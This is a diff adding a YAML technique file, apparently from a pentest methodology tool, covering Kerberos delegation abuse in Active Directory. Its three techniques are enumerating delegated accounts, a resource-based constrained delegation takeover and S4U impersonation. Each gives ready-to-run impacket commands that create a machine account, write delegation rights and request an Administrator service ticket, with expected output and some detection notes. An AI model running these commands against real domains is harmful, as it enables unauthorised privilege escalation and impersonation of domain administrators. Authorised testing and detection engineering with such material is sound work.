@@ -1,0 +1,77 @@
+id: delegation-rbcd
+title: Kerberos Delegation & RBCD Exploitation
+category: ad
+description: 'Methodology for Kerberos delegation vulnerabilities: Unconstrained Delegation (TGT harvesting), Constrained Delegation (S4U2Self/S4U2Proxy), and Resource-Based Constrained Delegation (RBCD).'
+triggers:
+  ports:
+    - 88
+    - 389
+    - 445
+tags:
+  - delegation
+  - rbcd
+  - s4u2proxy
+  - unconstrained
+  - kerberos
+techniques:
+  - id: delegation-find-accounts
+    title: Enumerate Accounts with Kerberos Delegation
+    phase: enumeration
+    purpose: Discover computers and service accounts configured with Unconstrained (`TRUSTED_FOR_DELEGATION`) or Constrained delegation.
+    commands:
+      - cmd: impacket-findDelegation '{{DOMAIN|corp.local}}/{{USERNAME}}:{{PASSWORD}}' -dc-ip {{TARGET}}
+    expectedOutput:
+      - 'AccountType: Computer | Name: IIS-SRV$ | Delegation: Unconstrained'
+      - 'AccountType: Service  | Name: svc_sql   | Delegation: Constrained (msDS-AllowedToDelegateTo: cifs/DC.corp.local)'
+    commonMistakes:
+      - Accounts configured for Unconstrained delegation will store incoming user TGTs in LSASS.
+    why: Delegation lets one account act for others; unconstrained/constrained/RBCD flags on accounts mark pre-built impersonation paths, so enumerating them finds the shortest route to privileged tickets.
+    detection: Targeted LDAP queries for userAccountControl delegation bits and msDS-AllowedToDelegateTo — reconnaissance, low on its own.
+    references:
+      - https://wadcoms.github.io/
+    tags:
+      - ad
+      - delegation
+      - enumeration
+  - id: delegation-rbcd-attack
+    title: Resource-Based Constrained Delegation (RBCD) Takeover
+    phase: privesc
+    purpose: Create a new machine account and configure `msDS-AllowedToActOnBehalfOfOtherIdentity` on the target computer object to impersonate Local Administrator.
+    commands:
+      - cmd: impacket-addcomputer '{{DOMAIN|corp.local}}/{{USERNAME}}:{{PASSWORD}}' -computer-name 'ATTACK-PC$' -computer-pass 'CompPass123!' -dc-ip {{TARGET}} && impacket-rbcd '{{DOMAIN|corp.local}}/{{USERNAME}}:{{PASSWORD}}' -delegate-to '{{TARGET_COMPUTER|FILE-SRV$}}' -delegate-from 'ATTACK-PC$' -action write -dc-ip {{TARGET}} && impacket-getST '{{DOMAIN|corp.local}}/ATTACK-PC$:CompPass123!' -spn 'cifs/{{TARGET_COMPUTER|FILE-SRV.corp.local}}' -impersonate Administrator -dc-ip {{TARGET}}
+    expectedOutput:
+      - '[+] Successfully added machine account ATTACK-PC$'
+      - '[+] Delegation rights modified successfully'
+      - '[*] Saving ticket in Administrator.ccache'
+    commonMistakes:
+      - '`MachineAccountQuota` in Active Directory must be greater than 0.'
+    why: Writing msDS-AllowedToActOnBehalfOfOtherIdentity on a target to a machine account you control lets S4U impersonate any user to that host — a WriteProperty becomes local admin.
+    detection: A new machine account (4741) plus a write to msDS-AllowedToActOnBehalfOfOtherIdentity (5136), then S4U ticket requests at the DC.
+    references:
+      - https://wadcoms.github.io/
+    tags:
+      - ad
+      - delegation
+      - rbcd
+      - privesc
+  - id: delegation-s4u-impersonate
+    title: Constrained Delegation S4U Impersonation (impacket-getST)
+    phase: exploitation
+    purpose: Abuse Constrained Delegation with Protocol Transition (S4U2Self / S4U2Proxy) to request a service ticket for any user (including Domain Admin).
+    commands:
+      - cmd: impacket-getST '{{DOMAIN|corp.local}}/{{USERNAME}}:{{PASSWORD}}' -spn 'cifs/{{TARGET}}' -impersonate Administrator -dc-ip {{TARGET}}
+    expectedOutput:
+      - '[*] Requesting S4U2self ticket...'
+      - '[*] Requesting S4U2proxy ticket...'
+      - '[*] Saving ticket in Administrator.ccache'
+    commonMistakes:
+      - Account must have `TRUSTED_TO_AUTHENTICATE_FOR_DELEGATION` (Protocol Transition) or require forwardable TGT.
+    why: Constrained delegation with protocol transition (S4U2Self + S4U2Proxy) lets a service request a ticket for any user to its allowed SPN, so a compromised delegated account impersonates Domain Admin.
+    detection: S4U2Self/S4U2Proxy TGS exchanges (4769) where the requester impersonates a privileged user it never interacts with normally.
+    references:
+      - https://wadcoms.github.io/
+    tags:
+      - ad
+      - delegation
+      - kerberos
+      - impersonation
